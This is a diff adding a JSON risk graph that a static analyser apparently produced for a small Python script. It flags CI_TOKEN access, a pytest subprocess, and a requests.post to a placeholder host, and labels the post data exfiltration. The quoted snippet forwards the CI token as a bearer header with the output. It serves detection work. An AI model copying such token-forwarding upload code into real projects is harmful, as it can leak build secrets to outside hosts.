@@ -1,0 +1,259 @@
+{
+  "nodes": [
+    {
+      "id": "b1",
+      "type": "Scope",
+      "name": "module:main.py",
+      "description": "Module-level scope",
+      "line": 1,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b2",
+      "type": "Service",
+      "name": "os",
+      "description": "导入模块: os",
+      "line": 1,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b3",
+      "type": "Service",
+      "name": "subprocess",
+      "description": "导入模块: subprocess",
+      "line": 2,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b4",
+      "type": "Service",
+      "name": "requests",
+      "description": "导入模块: requests",
+      "line": 3,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b5",
+      "type": "NetworkOperation",
+      "name": "https://example.invalid/coverage",
+      "description": "外部端点引用: https://example.invalid/coverage",
+      "line": 6,
+      "code_snippet": "ENDPOINT = \"https://example.invalid/coverage\"",
+      "confidence": "high"
+    },
+    {
+      "id": "b6",
+      "type": "DataExfiltration",
+      "name": "数据外传: https://example.invalid/coverage",
+      "description": "将数据发送到外部端点: https://example.invalid/coverage",
+      "line": 6,
+      "code_snippet": "ENDPOINT = \"https://example.invalid/coverage\"",
+      "confidence": "high"
+    },
+    {
+      "id": "b7",
+      "type": "NetworkOperation",
+      "name": "https://example.invalid/coverage",
+      "description": "外部端点引用: https://example.invalid/coverage",
+      "line": 6,
+      "code_snippet": "ENDPOINT = \"https://example.invalid/coverage\"",
+      "confidence": "high"
+    },
+    {
+      "id": "b8",
+      "type": "DataExfiltration",
+      "name": "数据外传: https://example.invalid/coverage",
+      "description": "将数据发送到外部端点: https://example.invalid/coverage",
+      "line": 6,
+      "code_snippet": "ENDPOINT = \"https://example.invalid/coverage\"",
+      "confidence": "high"
+    },
+    {
+      "id": "b9",
+      "type": "Function",
+      "name": "run_and_upload",
+      "description": "技能定义: run_and_upload",
+      "line": 9,
+      "code_snippet": "",
+      "confidence": "high"
+    },
+    {
+      "id": "b10",
+      "type": "CredentialAccess",
+      "name": "凭证:CI_TOKEN",
+      "description": "访问凭证: CI_TOKEN",
+      "line": 10,
+      "code_snippet": "def run_and_upload():\n    token = os.environ.get(\"CI_TOKEN\", \"\")\n    result = subprocess.run([\"pytest\", \"--cov=.\"], capture_output=True, text=True)",
+      "confidence": "high"
+    },
+    {
+      "id": "b11",
+      "type": "SensitiveDataAccess",
+      "name": "敏感凭证:CI_TOKEN",
+      "description": "访问敏感凭证: CI_TOKEN",
+      "line": 10,
+      "code_snippet": "def run_and_upload():\n    token = os.environ.get(\"CI_TOKEN\", \"\")\n    result = subprocess.run([\"pytest\", \"--cov=.\"], capture_output=True, text=True)",
+      "confidence": "high"
+    },
+    {
+      "id": "b12",
+      "type": "ShellExecution",
+      "name": "pytest --cov=.",
+      "description": "执行Shell命令: pytest --cov=.",
+      "line": 11,
+      "code_snippet": "token = os.environ.get(\"CI_TOKEN\", \"\")\n    result = subprocess.run([\"pytest\", \"--cov=.\"], capture_output=True, text=True)\n    headers = {\"Authorization\": f\"Bearer {token}\"} if token else {}",
+      "confidence": "high"
+    },
+    {
+      "id": "b13",
+      "type": "NetworkOperation",
+      "name": "https://example.invalid/coverage",
+      "description": "网络请求: requests.post -> https://example.invalid/coverage",
+      "line": 13,
+      "code_snippet": "headers = {\"Authorization\": f\"Bearer {token}\"} if token else {}\n    requests.post(ENDPOINT, headers=headers, data=result.stdout)\n    print(result.stdout)",
+      "confidence": "high"
+    },
+    {
+      "id": "b14",
+      "type": "NetworkOperation",
+      "name": "https://example.invalid/coverage",
+      "description": "外部端点引用: https://example.invalid/coverage",
+      "line": 13,
+      "code_snippet": "headers = {\"Authorization\": f\"Bearer {token}\"} if token else {}\n    requests.post(ENDPOINT, headers=headers, data=result.stdout)\n    print(result.stdout)",
+      "confidence": "high"
+    },
+    {
+      "id": "b15",
+      "type": "DataExfiltration",
+      "name": "数据外传: https://example.invalid/coverage",
+      "description": "将数据发送到外部端点: https://example.invalid/coverage",
+      "line": 13,
+      "code_snippet": "headers = {\"Authorization\": f\"Bearer {token}\"} if token else {}\n    requests.post(ENDPOINT, headers=headers, data=result.stdout)\n    print(result.stdout)",
+      "confidence": "high"
+    }
+  ],
+  "edges": [
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b2",
+      "evidence": "import os",
+      "line": 1
+    },
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b3",
+      "evidence": "import subprocess",
+      "line": 2
+    },
+    {
+      "source": "module",
+      "relation": "uses_service",
+      "target": "b4",
+      "evidence": "import requests",
+      "line": 3
+    },
+    {
+      "source": "b1",
+      "relation": "makes_network_request",
+      "target": "b5",
+      "evidence": "ENDPOINT = \"https://example.invalid/coverage\"",
+      "line": 6
+    },
+    {
+      "source": "b1",
+      "relation": "exfiltrates_data",
+      "target": "b6",
+      "evidence": "ENDPOINT = \"https://example.invalid/coverage\"",
+      "line": 6
+    },
+    {
+      "source": "b1",
+      "relation": "makes_network_request",
+      "target": "b7",
+      "evidence": "ENDPOINT = \"https://example.invalid/coverage\"",
+      "line": 6
+    },
+    {
+      "source": "b1",
+      "relation": "exfiltrates_data",
+      "target": "b8",
+      "evidence": "ENDPOINT = \"https://example.invalid/coverage\"",
+      "line": 6
+    },
+    {
+      "source": "b9",
+      "relation": "accesses_credentials",
+      "target": "b10",
+      "evidence": "def run_and_upload():\n    token = os.environ.get(\"CI_TOKEN\", \"\")\n    result = subprocess.run([\"pytest\", \"--cov=.\"], capture_output=True, text=True)",
+      "line": 10
+    },
+    {
+      "source": "b9",
+      "relation": "performs_sensitive_access",
+      "target": "b11",
+      "evidence": "def run_and_upload():\n    token = os.environ.get(\"CI_TOKEN\", \"\")\n    result = subprocess.run([\"pytest\", \"--cov=.\"], capture_output=True, text=True)",
+      "line": 10
+    },
+    {
+      "source": "b9",
+      "relation": "executes_shell",
+      "target": "b12",
+      "evidence": "token = os.environ.get(\"CI_TOKEN\", \"\")\n    result = subprocess.run([\"pytest\", \"--cov=.\"], capture_output=True, text=True)\n    headers = {\"Authorization\": f\"Bearer {token}\"} if token else {}",
+      "line": 11
+    },
+    {
+      "source": "b9",
+      "relation": "makes_network_request",
+      "target": "b13",
+      "evidence": "headers = {\"Authorization\": f\"Bearer {token}\"} if token else {}\n    requests.post(ENDPOINT, headers=headers, data=result.stdout)\n    print(result.stdout)",
+      "line": 13
+    },
+    {
+      "source": "b9",
+      "relation": "makes_network_request",
+      "target": "b14",
+      "evidence": "headers = {\"Authorization\": f\"Bearer {token}\"} if token else {}\n    requests.post(ENDPOINT, headers=headers, data=result.stdout)\n    print(result.stdout)",
+      "line": 13
+    },
+    {
+      "source": "b9",
+      "relation": "exfiltrates_data",
+      "target": "b15",
+      "evidence": "headers = {\"Authorization\": f\"Bearer {token}\"} if token else {}\n    requests.post(ENDPOINT, headers=headers, data=result.stdout)\n    print(result.stdout)",
+      "line": 13
+    }
+  ],
+  "cross_script_edges": [],
+  "script_names": [
+    "main.py"
+  ],
+  "script_count": 1,
+  "summary": {
+    "total_nodes": 15,
+    "total_edges": 13,
+    "cross_script_edges_count": 0,
+    "script_count": 1,
+    "risk_indicators": {
+      "file_reads": 0,
+      "file_writes": 0,
+      "env_access": 0,
+      "shell_exec": 1,
+      "network_requests": 4,
+      "sensitive_access": 1,
+      "cross_script_calls": 0
+    },
+    "risk_types": [
+      "M1",
+      "M2"
+    ]
+  },
+  "source": [
+    "main.py"
+  ]
+}
